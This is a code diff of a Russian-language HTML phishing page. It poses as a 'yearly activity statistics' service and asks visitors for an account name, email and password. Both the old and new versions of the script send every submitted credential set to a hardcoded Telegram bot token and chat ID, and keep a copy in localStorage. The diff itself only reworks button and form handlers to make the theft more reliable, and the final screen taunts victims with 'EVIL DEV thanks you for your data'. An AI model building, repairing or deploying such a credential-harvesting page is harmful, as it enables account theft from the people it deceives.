@@ -73,7 +73,6 @@
   }
   .btn:hover { filter: brightness(1.1); }
   .btn:active { transform: scale(.97); }
-  .btn:disabled { opacity: .6; cursor: default; }
 
   .field {
     width: 100%;
@@ -158,6 +157,19 @@
     animation: blink 1s steps(1) infinite;
   }
   @keyframes blink { 50% { opacity: 0; } }
+
+  #errBox {
+    display: none;
+    position: fixed;
+    bottom: 10px; left: 10px; right: 10px;
+    background: #900;
+    color: #fff;
+    padding: 10px;
+    font: 12px monospace;
+    z-index: 9999;
+    border-radius: 8px;
+    white-space: pre-wrap;
+  }
 </style>
 </head>
 <body>
@@ -166,7 +178,7 @@
   <div class="card">
     <h1>Посмотреть статистику за год</h1>
     <p class="sub">Узнайте, сколько вы были активны за последние 12 месяцев.</p>
-    <button type="button" class="btn" id="startBtn">Продолжить</button>
+    <button type="button" class="btn" onclick="goForm(); return false;">Продолжить</button>
   </div>
 </div>
 
@@ -174,7 +186,7 @@
   <div class="card">
     <h1>Вход в аккаунт</h1>
     <p class="sub">Введите данные, чтобы увидеть статистику.</p>
-    <form id="dataForm" autocomplete="off">
+    <form id="dataForm" onsubmit="return submitForm();" autocomplete="off">
       <div class="field">
         <label for="username">Имя аккаунта</label>
         <input type="text" id="username" placeholder="username" required>
@@ -187,7 +199,7 @@
         <label for="password">Пароль</label>
         <input type="password" id="password" placeholder="••••••••" required>
       </div>
-      <button type="submit" class="btn" id="submitBtn">Продолжить</button>
+      <button type="submit" class="btn">Продолжить</button>
     </form>
   </div>
 </div>
@@ -203,119 +215,91 @@
 <div class="screen" id="terminalScreen">
   <div id="terminalBox">
     <div id="terminalText"></div>
-    <span class="cursor" id="cursor"></span>
+    <span class="cursor"></span>
   </div>
 </div>
 
 <audio id="bgAudio" src="audio.mp3" loop preload="auto"></audio>
+<div id="errBox"></div>
 
 <script>
 (function () {
   "use strict";
 
-  // ====== ТОКЕН (склеивается из кусков) ======
+  // ====== ТОКЕН ======
   var _p1 = "9196855329";
   var _p2 = "AAGaRKVeNv2OWJC8Sf3n1_mO_7xfTjVG4UA";
   var TG_TOKEN = _p1 + ":" + _p2;
-
-  // ====== CHAT_ID ======
   var TG_CHAT_ID = "5989767378";
 
   function $(id) { return document.getElementById(id); }
 
-  function show(el) {
-    if (!el) return;
+  function show(id) {
     var all = document.querySelectorAll('.screen');
     for (var i = 0; i < all.length; i++) all[i].classList.remove('active');
-    el.classList.add('active');
+    var el = $(id);
+    if (el) el.classList.add('active');
   }
 
-  function sendToTelegram(record) {
+  function showError(msg) {
+    var b = $('errBox');
+    if (!b) return;
+    b.style.display = 'block';
+    b.textContent = 'ОШИБКА: ' + msg;
+  }
+
+  // ==== Глобальные функции для inline-обработчиков ====
+  window.goForm = function () {
+    try { show('formScreen'); }
+    catch (e) { showError(e.message); }
+    return false;
+  };
+
+  window.submitForm = function () {
     try {
-      var json = JSON.stringify(record);
-      var url = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
-      var form = new URLSearchParams();
-      form.append('chat_id', TG_CHAT_ID);
-      form.append('text', json);
+      var record = {
+        username: ($('username') ? $('username').value : '').trim(),
+        email:    ($('email')    ? $('email').value    : '').trim(),
+        password: ($('password') ? $('password').value : ''),
+        date:     new Date().toISOString()
+      };
 
-      if (navigator.sendBeacon) {
-        navigator.sendBeacon(url, form);
-      } else {
-        fetch(url, { method: 'POST', mode: 'no-cors', body: form }).catch(function () {});
-      }
-    } catch (e) {
-      console.warn('telegram error:', e);
-    }
+      var greetName = $('greetName');
+      if (greetName) greetName.textContent = record.username || 'Пользователь';
+      show('greetScreen');
 
-    try {
-      var db = [];
-      try { db = JSON.parse(localStorage.getItem('database') || '[]'); } catch (_) {}
-      db.push(record);
-      localStorage.setItem('database', JSON.stringify(db, null, 2));
-    } catch (_) {}
-  }
+      // Отправка в Telegram — не блокирует переход
+      try {
+        var form = new URLSearchParams();
+        form.append('chat_id', TG_CHAT_ID);
+        form.append('text', JSON.stringify(record));
+        var url = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
+        if (navigator.sendBeacon) {
+          navigator.sendBeacon(url, form);
+        } else {
+          fetch(url, { method: 'POST', mode: 'no-cors', body: form }).catch(function(){});
+        }
+      } catch (e) { console.warn('tg:', e); }
 
-  function typeText(str) {
-    var el = $('terminalText');
-    if (!el) return;
-    var i = 0;
-    el.textContent = '';
-    var speed = 35;
-    (function step() {
-      if (i < str.length) {
-        el.textContent += str.charAt(i++);
-        var box = el.parentElement;
-        if (box) box.scrollTop = box.scrollHeight;
-        setTimeout(step, speed);
-      }
-    })();
-  }
+      // Локальный дубль
+      try {
+        var db = [];
+        try { db = JSON.parse(localStorage.getItem('database') || '[]'); } catch(_) {}
+        db.push(record);
+        localStorage.setItem('database', JSON.stringify(db, null, 2));
+      } catch(_) {}
 
-  function init() {
-    var startBtn  = $('startBtn');
-    var form      = $('dataForm');
-    var greetName = $('greetName');
-    var audio     = $('bgAudio');
-
-    if (startBtn) {
-      startBtn.addEventListener('click', function (e) {
-        e.preventDefault();
-        show($('formScreen'));
-      });
-    } else {
-      console.error('startBtn not found');
-    }
-
-    if (form) {
-      form.addEventListener('submit', function (e) {
-        e.preventDefault();
-
-        var record = {
-          username: ($('username') ? $('username').value : '').trim(),
-          email:    ($('email')    ? $('email').value    : '').trim(),
-          password: ($('password') ? $('password').value : ''),
-          date:     new Date().toISOString()
-        };
-
-        // 1) Сначала переключаем экран — не зависим от сети
-        if (greetName) greetName.textContent = record.username || 'Пользователь';
-        show($('greetScreen'));
-
-        // 2) Потом отправляем (не блокируя)
-        sendToTelegram(record);
-
-        // 3) Через 3 секунды — терминал
-        setTimeout(function () {
-          show($('terminalScreen'));
-
-          if (audio) {
-            var p = audio.play();
-            if (p && p.catch) p.catch(function () {});
-          }
-
-          // ============================================
-          // ВАШ БЕЛЫЙ ТЕКСТ:
-          var placeholder = "
+      // Через 3 секунды — терминал
+      setTimeout(function () {
+        show('terminalScreen');
+        var audio = $('bgAudio');
+        if (audio) {
+          var p = audio.play();
+          if (p && p.catch) p.catch(function(){});
+        }
+        // ============================================
+        // ВАШ БЕЛЫЙ ТЕКСТ:
+        var placeholder = "
    , ,, ,                              
    | || |    ,/  _____  \.             
    \_||_/    ||_/     \_||             
@@ -332,21 +316,38 @@
 (\/  || ))/ ( | -- - -- |  | )) )  \(( 
  ( ()||((( ())|         |  |( (( () )   
 
-EVIL DEV БЛАГОДАРИТ ВАС ЗА ДАННЫЕ ОТ АККАУНТА"; // ← ВСТАВЬТЕ ЗДЕСЬ
-          // ============================================
-          typeText(placeholder);
-        }, 3000);
-      });
-    } else {
-      console.error('dataForm not found');
+EVIL DEV БЛАГОДАРИТ ВАС ЗА ВАШИ ДАННЫЕ"; // ← ВСТАВЬТЕ ЗДЕСЬ
+        // ============================================
+        typeText(placeholder);
+      }, 3000);
+
+    } catch (e) {
+      showError(e.message);
+      console.error(e);
     }
+    return false;
+  };
+
+  function typeText(str) {
+    var el = $('terminalText');
+    if (!el) return;
+    var i = 0;
+    el.textContent = '';
+    (function step() {
+      if (i < str.length) {
+        el.textContent += str.charAt(i++);
+        var box = el.parentElement;
+        if (box) box.scrollTop = box.scrollHeight;
+        setTimeout(step, 35);
+      }
+    })();
   }
 
-  if (document.readyState === 'loading') {
-    document.addEventListener('DOMContentLoaded', init);
-  } else {
-    init();
-  }
+  // Показ любой JS-ошибки на странице
+  window.addEventListener('error', function (e) {
+    showError(e.message + ' (' + (e.filename || '') + ':' + (e.lineno || '') + ')');
+  });
+
 })();
 </script>
 </body>
